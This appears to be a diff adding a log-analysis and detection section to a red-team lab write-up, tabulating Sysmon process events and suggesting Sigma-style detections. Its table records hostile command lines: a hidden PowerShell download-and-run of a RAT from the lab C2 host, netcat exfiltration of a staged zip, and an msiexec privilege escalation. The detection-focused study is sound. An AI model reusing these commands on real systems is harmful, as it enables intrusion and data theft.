@@ -174,3 +174,47 @@ vssadmin List Shadows
 
 <img width="1204" height="310" alt="Screenshot 2026-10-02 115402" src="https://github.com/user-attachments/assets/365543e3-2186-4b64-9160-07f05650a070" />
 <img width="955" height="294" alt="Screenshot 2026-10-02 115449" src="https://github.com/user-attachments/assets/20b29761-30c9-4285-94ab-619df31ab6e9" />
+
+## Phase 5: Log Analysis and Detection Evasion Review
+
+### Log Collection
+
+Sysmon logs were exported from the Windows 10 target using wevtutil filtering for Event ID 1 (process creation) and downloaded to the C2 server for analysis.
+
+```cmd
+wevtutil qe Microsoft-Windows-Sysmon/Operational /q:"*[System[EventID=1]]" /f:text > C:\Users\Public\sysmon_proc.txt
+```
+
+<img width="1245" height="58" alt="Screenshot 2026-10-02 115842" src="https://github.com/user-attachments/assets/a2c784e6-5321-46bc-95d0-1c8de9bb0fe3" />
+
+<img width="1197" height="380" alt="Screenshot 2026-10-02 115921" src="https://github.com/user-attachments/assets/2504f1f9-f83f-492a-bde9-5132c583ef37" />
+
+
+
+### Sysmon Event ID 1 Findings
+<img width="1409" height="522" alt="Screenshot 2026-10-02 121315" src="https://github.com/user-attachments/assets/6b8680ce-a0f5-45d9-96ab-2e818ab009ae" />
+
+
+| Timestamp | Process | Parent Process | Command Line |
+| :--- | :--- | :--- | :--- |
+| 2026-10-02 10:37 | powershell.exe | WINWORD.EXE | powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -Command "Invoke-WebRequest -Uri 'http://10.0.17.43:8080/rat1.exe' -OutFile 'C:\Users\Public\update.exe'; Start-Process 'C:\Users\Public\update.exe'" |
+| 2026-10-02 10:48 | update.exe | powershell.exe | C:\Users\Public\update.exe |
+| 2026-10-02 11:23 | cmd.exe | update.exe | C:\Users\Public\sysenum.bat |
+| 2026-10-02 11:25 | powershell.exe | cmd.exe | Compress-Archive -Path C:\Users\Public\enum_output.txt -DestinationPath C:\Users\Public\staged.zip |
+| 2026-10-02 11:37 | nc.exe | cmd.exe | C:\Users\Public\nc.exe 10.0.17.43 12500 < C:\Users\Public\staged.zip |
+| 2026-10-02 11:48 | msiexec.exe | update.exe | EuPzIsyRrbEh.msi |
+| 2026-10-02 11:53 | powershell.exe | cmd.exe | Get-WmiObject -List Win32_ShadowCopy .Create C:\ ClientAccessible |
+
+### Detection Analysis
+
+The most detectable event in this exercise is the AutoOpen macro spawning powershell.exe from WINWORD.EXE. This parent-child relationship is a well-known indicator of compromise covered by multiple Sigma rules targeting Office applications spawning scripting interpreters. Any SIEM with default Windows detection rules would flag this immediately.
+
+The Meterpreter payload running as update.exe and connecting back over HTTPS on port 12443 is less likely to be caught by signature-based rules since the traffic is encrypted and the filename appears benign. However a behavioral rule alerting on unknown executables in C:\Users\Public making outbound HTTPS connections would catch it.
+
+The netcat exfiltration on port 12500 is invisible to HTTP-based DLP or proxy inspection but would appear in raw netflow data as an unusual outbound TCP connection with a large data transfer to a non-standard port with no prior communication history.
+
+The always_install_elevated exploit generating msiexec.exe from a Meterpreter parent process is detectable by rules watching for msiexec spawning from unusual parent processes or writing to user temp directories.
+
+### Suggested Detection Improvement
+
+Adding a Sigma rule that alerts on any Office application spawning cmd.exe or powershell.exe would have caught the initial macro execution in Phase 1 before the payload ever ran. This is the highest-value improvement because it cuts the attack chain at the earliest possible point, preventing all subsequent phases from occurring.
